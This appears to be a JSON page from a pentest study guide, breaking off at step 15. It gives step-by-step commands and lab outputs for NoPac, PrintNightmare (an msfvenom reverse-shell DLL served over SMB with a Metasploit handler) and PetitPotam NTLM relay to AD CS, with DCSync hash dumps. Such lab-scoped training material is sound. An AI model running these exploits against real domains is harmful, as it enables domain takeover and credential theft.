@@ -1,0 +1,1164 @@
+{
+ "id": "4081e51238b58124ad5de20e1c30a59f",
+ "slug": "bleeding-edge",
+ "title": "Bleeding Edge Vulnerabilities — NoPac, PrintNightmare & PetitPotam",
+ "navTitle": "",
+ "icon": "💥",
+ "sector": "ad",
+ "group": "ad",
+ "groupLabel": "Active Directory",
+ "kind": "ad",
+ "order": 30,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "ad"
+ ],
+ "description": "run the three late-2021 attacks — NoPac, PrintNightmare and PetitPotam — as complete workflows: what to set up, which terminal owns which process, what the output must say before you continue, and which alternative branch to take. Commands are preserved from the source; only target values are parameterized.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "bleeding-edge-scope-risk-and-conventions",
+   "title": "Scope, risk and conventions",
+   "rawTitle": "1. Scope, risk and conventions",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "**Lab only.** These are dual-use exploitation procedures. Run them only in an authorised lab or engagement, with written approval. PrintNightmare can crash the print spooler and cause a service outage.",
+      "**Artefacts.** Every path here leaves something behind: a renamed machine account, a `.ccache` file, an SMB service, an imported ticket. Record what you created so it can be removed and reported.",
+      "**Metasploit budget.** The PrintNightmare handler is a Metasploit module. Under the OSCP rules the Metasploit allowance is one machine across the exam — spend it deliberately.",
+      "**Tool naming.** The source uses the legacy Impacket script names (`scanner.py`, `rpcdump.py`, `secretsdump.py`, `smbserver.py`, `ntlmrelayx.py`). Kali also ships them prefixed as `impacket-secretsdump`, `impacket-rpcdump` and so on; the arguments are the same. The source spelling is kept below.",
+      "**Status.** Nothing on this page was executed against a domain. Flags for `impacket-secretsdump` and `impacket-rpcdump` were checked against the installed binaries; the rest is documented from the source, so every step is **Documented**."
+     ]
+    },
+    {
+     "type": "table",
+     "headers": [
+      "Attack",
+      "CVEs",
+      "Auth needed",
+      "Key precondition",
+      "End state"
+     ],
+     "rows": [
+      [
+       "NoPac / SamAccountName spoofing",
+       "CVE-2021-42278, CVE-2021-42287",
+       "Standard domain user",
+       "`ms-DS-MachineAccountQuota` above 0",
+       "SYSTEM shell on the DC, or a ccache for DCSync"
+      ],
+      [
+       "PrintNightmare",
+       "CVE-2021-34527, CVE-2021-1675",
+       "Standard domain user",
+       "Spooler running, MS-RPRN/MS-PAR exposed",
+       "SYSTEM via a DLL loaded from your SMB share"
+      ],
+      [
+       "PetitPotam / MS-EFSRPC",
+       "CVE-2021-36942",
+       "None",
+       "AD CS web enrollment reachable, NTLM not blocked",
+       "DC machine certificate → TGT → DCSync"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "bleeding-edge-nopac-samaccountname-spoofing",
+   "title": "NoPac — SamAccountName spoofing",
+   "rawTitle": "2. NoPac — SamAccountName spoofing",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Two CVEs combine into one command. CVE-2021-42278 is a SAM bypass that lets a computer account's sAMAccountName be changed; CVE-2021-42287 is a flaw in the Kerberos PAC in AD DS, so the KDC issues a TGS for the closest matching name — which is now the DC's. Authenticated users may add up to ten computers by default, which is the whole foothold."
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-01",
+     "n": "01",
+     "title": "Install Impacket and clone the exploit",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "git clone https://github.com/SecureAuthCorp/impacket.git\npython setup.py install"
+      },
+      {
+       "lang": "bash",
+       "code": "git clone https://github.com/Ridter/noPac.git"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "purpose": "noPac drives Impacket to talk to the DC, upload a payload and run commands, so Impacket must be importable before anything else. The tool is already at `/opt/noPac` on the source's ATTACK01 host.",
+      "prereqs": "Python 3 and git on the attack host; outbound access to GitHub if the tools are not preinstalled.",
+      "lookFor": "the clone completing and `setup.py install` finishing without a traceback.",
+      "failure": "`python setup.py install` run from outside the `impacket` directory fails with “no such file”. The source shows the command without a `cd`; run it from inside the cloned repository.",
+      "decision": "",
+      "next": "Step 02.",
+      "mistake": "",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-02",
+     "n": "02",
+     "title": "Scan the DC for the vulnerability",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "sudo python3 scanner.py <DOMAIN>/<USERNAME>:<PASSWORD> -dc-ip <DOMAIN_CONTROLLER_IP> -use-ldap"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "[*] Current ms-DS-MachineAccountQuota = 10\n[*] Got TGT with PAC from 172.16.5.5. Ticket size 1484\n[*] Got TGT from ACADEMY-EA-DC01.INLANEFREIGHT.LOCAL. Ticket size 663"
+      }
+     ],
+     "fields": {
+      "purpose": "confirm the DC will issue a TGT under a spoofed machine name before attempting the exploit. A standard domain user is enough.",
+      "prereqs": "a valid low-privilege domain credential; network route to the DC on 389/636.",
+      "lookFor": "the machine-account quota, then two TGTs — one with a PAC from the DC IP and one from the DC's FQDN.",
+      "success": "both TGT lines present → the DC is vulnerable; continue to Step 03.",
+      "failure": "`ms-DS-MachineAccountQuota = 0` → your user cannot add a machine account, and this attack cannot run. The source notes that setting it to 0 blocks this and several other AD attacks. No TGT issued → the host is patched; stop this branch.",
+      "decision": "",
+      "next": "Step 03.",
+      "mistake": "ignoring the quota line because the rest of the scan looked healthy. The quota is the gate.",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-03",
+     "n": "03",
+     "title": "Get a SYSTEM shell",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "sudo python3 noPac.py <DOMAIN>/<USERNAME>:<PASSWORD> -dc-ip <DOMAIN_CONTROLLER_IP> -dc-host <DC_HOSTNAME> -shell --impersonate administrator -use-ldap"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "[*] Adding Computer Account \"WIN-LWJFQMAXRVN$\"\n[*] MachineAccount \"WIN-LWJFQMAXRVN$\" password = &A#x8X^5iLva\n[*] WIN-LWJFQMAXRVN$ sAMAccountName == ACADEMY-EA-DC01\n[*] Saving ticket in ACADEMY-EA-DC01.ccache\n[*] Resting the machine account to WIN-LWJFQMAXRVN$\n[*] Restored WIN-LWJFQMAXRVN$ sAMAccountName to original value\n[*] Impersonating administrator\n[*]     Requesting S4U2self\n[*] Saving ticket in administrator.ccache\n[*] Attempting to del a computer with the name: WIN-LWJFQMAXRVN$\n[-] Delete computer WIN-LWJFQMAXRVN$ Failed! Maybe the current user does not have permission.\n[*] Exploiting..\n[!] Launching semi-interactive shell - Careful what you execute\nC:\\Windows\\system32>"
+      }
+     ],
+     "fields": {
+      "purpose": "add a computer account, rename it to the DC's sAMAccountName, request tickets, impersonate the built-in Administrator and drop into a semi-interactive shell.",
+      "prereqs": "Step 02 confirmed the quota and a spoofed TGT. `noPac.py` is a GitHub PoC (`cube0x0/noPac`), not a Kali package — clone that repository and run the script from its directory; it is **not** present on the build host used for this audit.",
+      "lookFor": "the machine account being added, its sAMAccountName matching the DC, the tickets saved, and the semi-interactive shell prompt.",
+      "success": "`Launching semi-interactive shell` and a `C:\\Windows\\system32>` prompt → you have SYSTEM-level command execution on the DC. Find the tickets (Step 04) or DCSync directly (Step 05).",
+      "failure": "the shell opens but every command fails → an AV/EDR product is blocking the service-based execution. See “Windows Defender and the smbexec footprint” below. The failed delete of the machine account is expected on the lab DC and does not invalidate the cached ticket — the sAMAccountName was already restored.",
+      "decision": "",
+      "next": "Step 04.",
+      "mistake": "typing `cd`. This is an `smbexec` shell: it has no directory context, so use absolute paths for every command.",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-04",
+     "n": "04",
+     "title": "Find the tickets it wrote",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "ls"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "administrator_DC01.INLANEFREIGHT.local.ccache  noPac.py   requirements.txt  utils\nREADME.md  scanner.py"
+      }
+     ],
+     "fields": {
+      "purpose": "locate the ccache files written into the directory where the exploit ran. They are reusable credential material for pass-the-ticket.",
+      "lookFor": "one cache per identity, alongside the exploit files.",
+      "success": "an `administrator_*.ccache` → use it for pass-the-ticket, or continue to Step 05.",
+      "decision": "",
+      "next": "Step 05, or the pass-the-hash step on the Active Directory page.",
+      "mistake": "",
+      "evidence": "the file names and their timestamps; note where they are so they can be deleted."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-05",
+     "n": "05",
+     "title": "DCSync the built-in Administrator",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "sudo python3 noPac.py <DOMAIN>/<USERNAME>:<PASSWORD> -dc-ip <DOMAIN_CONTROLLER_IP> -dc-host <DC_HOSTNAME> --impersonate administrator -use-ldap -dump -just-dc-user <DOMAIN_PART1>/administrator"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "[*] Alreay have user administrator ticket for target ACADEMY-EA-DC01.INLANEFREIGHT.LOCAL\n[*] Exploiting..\n[*] Dumping Domain Credentials (domain\\uid:rid:lmhash:nthash)\n[*] Using the DRSUAPI method to get NTDS.DIT secrets\ninlanefreight.local\\administrator:500:aad3b435b51404eeaad3b435b51404ee:88ad09182de639ccc6579eb0849751cf:::\n[*] Kerberos keys grabbed\n[*] Cleaning up..."
+      }
+     ],
+     "fields": {
+      "purpose": "skip the shell and go straight to the hash — noPac reuses the cached Administrator ticket and calls `secretsdump` over DRSUAPI.",
+      "prereqs": "Steps 02–03 completed at least once; the Administrator ticket is already in cache. Run `noPac.py` from the cloned PoC directory described in Step 03.",
+      "lookFor": "the DRSUAPI line and the `administrator:500:` hash entry.",
+      "success": "the `administrator:500:` line includes the NT hash → pass-the-hash or use it for further DCSync. The `-dump` path still writes a ccache to disk, so clean it up.",
+      "decision": "",
+      "next": "authenticate with the hash (Active Directory page, pass-the-hash) and prove access on each machine.",
+      "mistake": "assuming “Cleaning up” removed the ccache. It did not — Step 04 still applies.",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "h3",
+     "text": "Windows Defender and the smbexec footprint"
+    },
+    {
+     "type": "p",
+     "text": "The first thing `smbexec` does is create a service called **BTOBTO**. A second service, **BTOBO**, is created and each command you type is written into `execute.bat`, echoed to a temporary file, executed, then deleted. That write-execute-delete cycle per command is what gets flagged."
+    },
+    {
+     "type": "quote",
+     "text": "**Source screenshot, transcribed:** Windows Security alert — `VirTool:Win32/MSPSEexecCommand`, alert level Severe, status Removed, dated 3/25/2022."
+    },
+    {
+     "type": "p",
+     "text": "If opsec matters, avoid `smbexec`-based execution. On an exam it is acceptable; on a real assessment it is a signature you cannot un-ring."
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "bleeding-edge-printnightmare-spooler-rce",
+   "title": "PrintNightmare — spooler RCE",
+   "rawTitle": "3. PrintNightmare — spooler RCE",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Two vulnerabilities in the Print Spooler service present on every Windows host: CVE-2021-34527 and CVE-2021-1675. Local privilege escalation is covered on the Windows Privilege Escalation page; here it is remote code execution against a Windows Server 2019 Domain Controller. This workflow needs **three terminals**: one serves the payload, one catches the callback, one runs the exploit."
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-06",
+     "n": "06",
+     "title": "Install cube0x0's exploit and Impacket fork",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "git clone https://github.com/cube0x0/CVE-2021-1675.git"
+      },
+      {
+       "lang": "bash",
+       "code": "pip3 uninstall impacket\ngit clone https://github.com/cube0x0/impacket\ncd impacket\npython3 ./setup.py install"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "purpose": "the exploit relies on cube0x0's Impacket fork. Stock Impacket will not do — this is the most common reason the exploit fails. The fork is already installed on the source's ATTACK01 host.",
+      "lookFor": "the uninstall completing and the fork installing cleanly.",
+      "failure": "leaving stock Impacket in place produces an RPC error at exploit time, not at install time. If Step 11 fails while binding, re-check this step first.",
+      "decision": "",
+      "next": "Step 07.",
+      "mistake": "",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-07",
+     "n": "07",
+     "title": "Terminal 3: confirm the spooler interfaces",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "rpcdump.py @<DOMAIN_CONTROLLER_IP> | egrep 'MS-RPRN|MS-PAR'"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "Protocol: [MS-PAR]: Print System Asynchronous Remote Protocol\nProtocol: [MS-RPRN]: Print System Remote Protocol"
+      }
+     ],
+     "fields": {
+      "purpose": "prove the Print System Asynchronous Remote Protocol and Print System Remote Protocol are exposed before building a payload.",
+      "prereqs": "`rpcdump.py` is Impacket's endpoint mapper. Kali/Debian ship it as `impacket-rpcdump` (package `impacket`) — if the legacy name is `command not found`, run `impacket-rpcdump @<DOMAIN_CONTROLLER_IP>` with the same arguments. Source checkouts and upstream `pip install impacket` provide the `.py` name.",
+      "lookFor": "the two protocol lines.",
+      "success": "both lines → continue to Step 08.",
+      "failure": "neither line → the spooler interface is not exposed (patched, disabled, or firewalled); stop this branch. Do not continue to the payload steps.",
+      "decision": "",
+      "next": "Step 08.",
+      "mistake": "",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-08",
+     "n": "08",
+     "title": "Terminal 1: build the DLL payload",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<ATTACKER_IP> LPORT=8080 -f dll > backupscript.dll"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload\n[-] No arch selected, selecting arch: x64 from the payload\nNo encoder specified, outputting raw payload\nPayload size: 510 bytes\nFinal size of dll file: 8704 bytes"
+      }
+     ],
+     "fields": {
+      "lookFor": "the final size line and a non-empty `backupscript.dll`.",
+      "decision": "",
+      "next": "Step 09.",
+      "mistake": "",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "**Purpose:** produce the DLL the target will load from your SMB share.",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-09",
+     "n": "09",
+     "title": "Terminal 1: serve the DLL over SMB (keep this terminal open)",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "sudo smbserver.py -smb2support CompData /path/to/backupscript.dll"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "Impacket v0.9.24.dev1+20210704.162046.29ad5792 - Copyright 2021 SecureAuth Corporation\n[*] Config file parsed\n[*] Callback added for UUID 4B324FC8-1670-01D3-1278-5A47BF6EE188 V:3.0\n[*] Callback added for UUID 6BFFD098-A112-3610-9833-46C3F87E345A V:1.0"
+      }
+     ],
+     "fields": {
+      "purpose": "host the payload at a UNC path the target can reach. This process must stay running until the exploit has pulled the DLL.",
+      "prereqs": "`backupscript.dll` exists at the path you pass; port 445 free on the attack host. Kali ships Impacket's SMB server as `impacket-smbserver` (package `impacket`); if `smbserver.py` is `command not found`, use `impacket-smbserver` with the same arguments.",
+      "lookFor": "the share starting and the callbacks registered.",
+      "success": "the server is listening → leave Terminal 1 open and move to Step 10 in a second terminal.",
+      "failure": "port 445 already in use → stop the conflicting service (for example a previous `smbserver`) before retrying.",
+      "decision": "",
+      "next": "Step 10 (different terminal).",
+      "mistake": "",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-10",
+     "n": "10",
+     "title": "Terminal 2: start the handler (keep this terminal open)",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "msfconsole -q\nuse exploit/multi/handler\nset PAYLOAD windows/x64/meterpreter/reverse_tcp\nset LHOST <ATTACKER_IP>\nset LPORT 8080\nrun"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "[msf](Jobs:0 Agents:0) >> use exploit/multi/handler\n[*] Using configured payload generic/shell_reverse_tcp\n[msf](Jobs:0 Agents:0) exploit(multi/handler) >> set PAYLOAD windows/x64/meterpreter/reverse_tcp\nPAYLOAD => windows/x64/meterpreter/reverse_tcp\n[msf](Jobs:0 Agents:0) exploit(multi/handler) >> set LHOST 172.16.5.225\nLHOST => 10.3.88.114\n[msf](Jobs:0 Agents:0) exploit(multi/handler) >> run\n[*] Started reverse TCP handler on 172.16.5.225:8080"
+      }
+     ],
+     "fields": {
+      "purpose": "catch the reverse shell the DLL will open. The port must match Step 08 (`8080`).",
+      "lookFor": "",
+      "success": "`Started reverse TCP handler` → leave Terminal 2 open.",
+      "decision": "",
+      "next": "Step 11 (Terminal 3).",
+      "mistake": "the source's echoed `LHOST => 10.3.88.114` does not match the `set` value — a copy/paste artefact in the original output. Confirm the handler is bound to your own attack IP before firing the exploit.",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-11",
+     "n": "11",
+     "title": "Terminal 3: fire the exploit at the UNC path",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "sudo python3 CVE-2021-1675.py <DOMAIN>/<USERNAME>:<PASSWORD>@<DOMAIN_CONTROLLER_IP> '\\\\<ATTACKER_IP>\\CompData\\backupscript.dll'"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "[*] Connecting to ncacn_np:172.16.5.5[\\PIPE\\spoolss]\n[+] Bind OK\n[+] pDriverPath Found C:\\Windows\\System32\\DriverStore\\FileRepository\\ntprint.inf_amd64_83aa9aebf5dffc96\\Amd64\\UNIDRV.DLL\n[*] Executing \\??\\UNC\\172.16.5.225\\CompData\\backupscript.dll\n[*] Try 1...\n[*] Stage0: 0\n[*] Try 2...\n[*] Stage0: 0\n[*] Try 3...\n\n<SNIP>"
+      }
+     ],
+     "fields": {
+      "purpose": "call the spooler with a driver path pointing at your share, so the DC loads and executes the DLL.",
+      "prereqs": "Step 07 confirmed MS-RPRN/MS-PAR; Step 09's share is still running; Step 10's handler is listening on the same port.",
+      "lookFor": "the RPC bind, the discovered driver path, then the UNC execution attempt.",
+      "success": "`Bind OK`, `pDriverPath Found`, and the UNC execute line → watch Terminal 2 for the session. The repeated `Try` / `Stage0: 0` lines are trimmed here; the source shows three iterations before the callback.",
+      "failure": "bind failure → wrong Impacket (Step 06). No `pDriverPath` → the spooler is not exposing the expected driver. Target cannot reach your share → check routing and that `smbserver` bound to the right interface.",
+      "decision": "",
+      "next": "Step 12.",
+      "mistake": "",
+      "evidence": "the exploit output plus the moment the session opens."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-12",
+     "n": "12",
+     "title": "Terminal 2: catch the session and confirm SYSTEM",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "shell\nwhoami"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "[*] Sending stage (200262 bytes) to 172.16.5.5\n[*] Meterpreter session 1 opened (172.16.5.225:8080 -> 172.16.5.5:58048 ) at 2022-03-29 13:06:20 -0400\n\n(Meterpreter 1)(C:\\Windows\\system32) > shell\nProcess 5912 created.\nChannel 1 created.\nMicrosoft Windows [Version 10.0.17763.737]\n\nC:\\Windows\\system32>whoami\nnt authority\\system"
+      }
+     ],
+     "fields": {
+      "purpose": "drop from Meterpreter into a shell on the DC and confirm the privilege level.",
+      "lookFor": "",
+      "success": "`nt authority\\system` on the DC → a standard domain user became SYSTEM. Prove the machine and start documenting.",
+      "decision": "",
+      "next": "",
+      "mistake": "",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "**Risk:** this exploit can crash the print spooler on the target and disrupt a service. If that service matters to the client, you have caused an outage. Get written approval before running it. **Cleanup:** stop Terminal 1 (`smbserver`) and Terminal 2 (the handler) with `Ctrl-C` once the session is no longer needed. Neither the source nor this page ran that teardown; it is standard operator hygiene, not a documented command.",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "bleeding-edge-petitpotam-coercion-to-ad-cs",
+   "title": "PetitPotam — coercion to AD CS",
+   "rawTitle": "4. PetitPotam — coercion to AD CS",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "CVE-2021-36942, patched August 2021. An unauthenticated attacker coerces a Domain Controller to authenticate over NTLM on port 445, abusing MS-EFSRPC through the Local Security Authority Remote Protocol (LSARPC). Where AD CS exists, the coercion becomes a chain: the DC's authentication is relayed to the CA's Web Enrollment page, which signs a certificate for the DC machine account; that certificate requests a TGT, and DCs hold replication rights."
+    },
+    {
+     "type": "table",
+     "headers": [
+      "Step",
+      "Tool",
+      "Result"
+     ],
+     "rows": [
+      [
+       "1. Coerce the DC",
+       "PetitPotam",
+       "NTLM authentication to your host"
+      ],
+      [
+       "2. Relay to the CA",
+       "ntlmrelayx",
+       "base64 certificate for the DC machine account"
+      ],
+      [
+       "3. Certificate to TGT",
+       "gettgtpkinit (Linux) or Rubeus (Windows)",
+       "a `.ccache` or a kirbi in memory"
+      ],
+      [
+       "4. TGT to hashes",
+       "secretsdump or Mimikatz dcsync",
+       "Administrator and `krbtgt` NT hashes"
+      ]
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-13",
+     "n": "13",
+     "title": "Terminal 1: start the relay at the CA (keep this terminal open)",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "sudo ntlmrelayx.py -debug -smb2support --target http://<CA_HOSTNAME>.<DOMAIN>/certsrv/certfnsh.asp --adcs --template DomainController"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "[*] Protocol Client DCSYNC loaded..\n[*] Protocol Client SMB loaded..\n[+] Protocol Attack HTTP loaded..\n[+] Protocol Attack SMB loaded..\n[*] Running in relay mode to single host\n[*] Setting up SMB Server\n[*] Setting up HTTP Server\n[*] Servers started, waiting for connections"
+      }
+     ],
+     "fields": {
+      "purpose": "listen for the DC's NTLM authentication and relay it to the CA's Web Enrollment endpoint, requesting a certificate from the DomainController template.",
+      "prereqs": "the CA host and its `/certsrv` URL are known; port 445 free on the attack host for the relay's SMB server. If the CA is unknown, `certipy find` can locate it. Kali ships the relay as `impacket-ntlmrelayx` (package `impacket`) — use that name if `ntlmrelayx.py` is `command not found`; the arguments are the same.",
+      "lookFor": "both servers starting and `Running in relay mode to single host`.",
+      "success": "`Servers started, waiting for connections` → leave Terminal 1 open and coerce in Step 14.",
+      "failure": "port 445 in use → stop the conflicting SMB server. Wrong CA path → the relay connects but the certificate request fails at the HTTP stage.",
+      "decision": "",
+      "next": "Step 14 (different terminal).",
+      "mistake": "",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-14",
+     "n": "14",
+     "title": "Terminal 2: coerce the DC to authenticate",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "python3 PetitPotam.py <ATTACKER_IP> <DOMAIN_CONTROLLER_IP>"
+      }
+     ],
+     "outputs": [
+      {
+       "lang": "output",
+       "code": "Trying pipe lsarpc\n[-] Connecting to ncacn_np:172.16.5.5[\\PIPE\\lsarpc]\n[+] Connected!\n[+] Binding to c681d488-d850-11d0-8c52-00c04fd90f7e\n[+] Successfully bound!\n[-] Sending EfsRpcOpenFileRaw!\n\n[+] Got expected ERROR_BAD_NETPATH exception!!\n[+] Attack worked!"
+      }
+     ],
+     "fields": {
+      "purpose": "trigger the EFSRPC call that makes the DC authenticate to your relay. No credentials needed.",
+      "prereqs": "Step 13's relay is listening. `PetitPotam.py` is an Impacket example script, not a package binary, and is **not** installed on the build host used for this audit — fetch it from the Impacket repository (`examples/PetitPotam.py`) or use `impacket-PetitPotam` where your package ships it.",
+      "lookFor": "a successful bind, then the expected error after `EfsRpcOpenFileRaw`.",
+      "success": "`ERROR_BAD_NETPATH` followed by `Attack worked!` → the DC authenticated to the relay. Return to Terminal 1 for the certificate.",
+      "failure": "no bind → LSARPC blocked or the host is patched. Bind but no `ERROR_BAD_NETPATH` → the coercion did not fire; confirm the relay was listening first.",
+      "decision": "",
+      "next": "read Terminal 1.",
+      "mistake": "",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "h3",
+     "text": "Relay result — certificate issued"
+    },
+    {
+     "type": "p",
+     "text": "The certificate is printed by the relay in Terminal 1, not by PetitPotam. The source output, with the ~9 KB base64 body trimmed:"
+    },
+    {
+     "type": "output",
+     "lang": "output",
+     "code": "[*] SMBD-Thread-4: Connection from INLANEFREIGHT/ACADEMY-EA-DC01$@172.16.5.5 controlled, attacking target http://ACADEMY-EA-CA01.INLANEFREIGHT.LOCAL\n[*] HTTP server returned error code 200, treating as a successful login\n[*] Authenticating against http://ACADEMY-EA-CA01.INLANEFREIGHT.LOCAL as INLANEFREIGHT/ACADEMY-EA-DC01$ SUCCEED\n[*] Generating CSR...\n[*] CSR generated!\n[*] Getting certificate...\n[*] GOT CERTIFICATE!\n[*] Base64 certificate of user ACADEMY-EA-DC01$:\nMIIStQIBAzCCEn8GCSqGSIb3DQEHAaCCEnAEghJsMIISaDCCCJ8GCSqGSIb3DQEHBqCCCJAwggiMAgEAMIIIhQYJKoZIhvcNAQcBMBwGCiqGSIb3DQEMAQMwDgQItd0rgWuhmI0CAggAgIIIWAvQEknxhpJWLyXiVGcJcDVCquWE6Ixzn86jywWY4HdhG624zmBgJKXB6OVV9bRODMejBhEoLQQ+jMVNrNoj3wxg6z/QuWp2pWrXS9zwt7bc1SQpMcCjfiFalKIlpPQQiti7xvTMokV+X6YlhUokM9yz3jTAU0ylvw82LoKsKMCKVx0mnhVDUlxR+i1Irn4piInOVfY0c2IAGDdJViVdXgQ7njtkg0R+Ab0CWrqLCtG6nVPIJbxFE5O84s+P3xMBgYoN4cj\n\n<SNIP>\n\n[*] Skipping user ACADEMY-EA-DC01$ since attack was already performed"
+    },
+    {
+     "type": "p",
+     "text": "**Look for:** `GOT CERTIFICATE!` and the `Base64 certificate of user...` line. Copy the entire base64 body into `<BASE64_BLOB>` for Step 16."
+    },
+    {
+     "type": "p",
+     "text": "**Failure path:** `Authenticating... SUCCEED` never appears → the relay did not receive usable credentials. A second coercion returns `Skipping user... attack was already performed`; that is the relay refusing a duplicate, not a new failure."
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-15",
+     "n": "15",
+     "title": "Alternative: other coercion triggers",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "powershell",
